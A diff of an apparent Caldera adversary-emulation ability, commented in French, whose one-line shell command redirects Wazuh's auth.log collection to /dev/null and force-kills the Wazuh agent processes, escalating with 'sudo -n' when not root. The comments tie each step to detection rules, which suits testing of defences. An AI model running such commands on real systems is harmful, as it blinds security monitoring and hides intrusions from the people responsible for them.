@@ -4,7 +4,14 @@
 #      vers /dev/null) -> détecté par la FIM sur ossec.conf (règle 100060) ;
 #   2. tue brutalement les processus de l'agent (kill -9, sans arrêt gracieux)
 #      -> l'agent devient silencieux -> déconnexion détectée (règle 100061).
+#      Le ciblage se fait sur le NOM du process (pkill '^wazuh-'), PAS sur la
+#      ligne de commande (pkill -f) : avec -f, le motif « wazuh-... » figurant
+#      dans la cmdline du shell qui exécute la capacité le ferait s'auto-tuer
+#      avant la fin (lien en échec, neutralisation incomplète).
 # Le délai (sleep) laisse la FIM remonter l'altération avant la coupure.
+# Modifier ossec.conf et tuer les processus Wazuh (root) exige les droits root :
+# si l'agent n'est pas root (pivot en labuser), les commandes passent par sudo
+# (élévation T1548.003 obtenue précédemment).
 # NB : commande sur UNE seule ligne (Caldera supprime les sauts de ligne).
 - id: e7a2b9c4-1f8d-4e63-a052-9c3b7d14f6e8
   name: Neutralisation de l'agent de supervision
@@ -17,4 +24,4 @@
     linux:
       sh:
         command: |-
-          sed -i 's#<location>/var/log/auth.log</location>#<location>/dev/null</location>#g' /var/ossec/etc/ossec.conf 2>/dev/null; sleep 5; pkill -9 -f 'wazuh-agentd|wazuh-modulesd|wazuh-logcollector|wazuh-syscheckd|wazuh-execd' 2>/dev/null; echo "defenses neutralisees : collecte auth.log desactivee + agent wazuh tue"
+          SU=; [ "$(id -u)" -ne 0 ] && SU='sudo -n'; $SU sed -i 's#<location>/var/log/auth.log</location>#<location>/dev/null</location>#g' /var/ossec/etc/ossec.conf 2>/dev/null; sleep 5; $SU pkill -9 '^wazuh-' 2>/dev/null; echo "defenses neutralisees : collecte auth.log desactivee + agent wazuh tue"
